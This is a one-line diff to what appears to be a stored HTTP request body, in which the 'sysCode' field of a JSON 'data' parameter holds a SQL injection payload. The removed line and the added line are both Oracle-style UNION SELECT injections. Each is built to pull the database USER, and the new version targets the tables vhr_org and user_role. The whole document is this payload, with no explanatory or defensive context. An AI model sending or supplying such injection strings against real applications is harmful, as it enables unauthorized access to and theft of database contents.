@@ -1,1 +1,1 @@
-data={"sysCode":"('X')+and+1=0+UNION+SELECT+USER,1,1+FROM+dual+WHERE+1=?+OR+1=1+--+"}&isSecurity=0
+data={"sysCode":"('X')+UNION+SELECT+(SELECT+USER+FROM+dual),1,1+FROM+vhr_org+vhr,user_role+u+WHERE+1=1"}&isSecurity=0
